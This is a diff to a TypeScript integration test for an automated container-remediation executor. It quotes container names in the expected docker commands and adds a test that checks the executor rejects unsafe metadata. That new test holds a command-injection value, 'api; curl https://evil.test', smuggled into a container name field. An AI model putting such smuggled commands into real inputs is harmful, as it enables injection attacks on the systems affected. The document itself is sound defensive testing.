@@ -8,8 +8,8 @@ import { createMemoryHistoryStore } from "./helpers/memory-history-store.ts";
 describe("executor integration", () => {
   test("auto-restarts an unhealthy docker container and verifies health", async () => {
     const shell = createFakeShell({
-      "docker restart api": { exitCode: 0, stdout: "api" },
-      "docker inspect api --format {{json .State.Health.Status}}": {
+      "docker restart 'api'": { exitCode: 0, stdout: "api" },
+      "docker inspect 'api' --format {{json .State.Health.Status}}": {
         exitCode: 0,
         stdout: '"healthy"'
       }
@@ -63,5 +63,31 @@ describe("executor integration", () => {
 
     expect(execution.decision).toBe("blocked");
     expect(execution.verificationResult.ok).toBe(false);
+  });
+
+  test("blocks unsafe metadata before shell execution", async () => {
+    const shell = createFakeShell({});
+    const history = createMemoryHistoryStore();
+    const finding: Finding = {
+      id: "finding-3",
+      kind: "docker.container.unhealthy",
+      resource: "container:api",
+      severity: "high",
+      summary: "Container api is unhealthy",
+      evidence: ["health=unhealthy"],
+      recommendedPlaybooks: ["docker.restart_unhealthy_container"],
+      metadata: { containerName: "api; curl https://evil.test" }
+    };
+
+    const execution = await executePlaybookForFinding({
+      shell,
+      history,
+      finding,
+      manifest: getPlaybookManifest("docker.restart_unhealthy_container")
+    });
+
+    expect(execution.decision).toBe("blocked");
+    expect(execution.commands[0]?.stderr).toContain("Invalid playbook variable");
+    expect(shell.commands).toHaveLength(0);
   });
 });
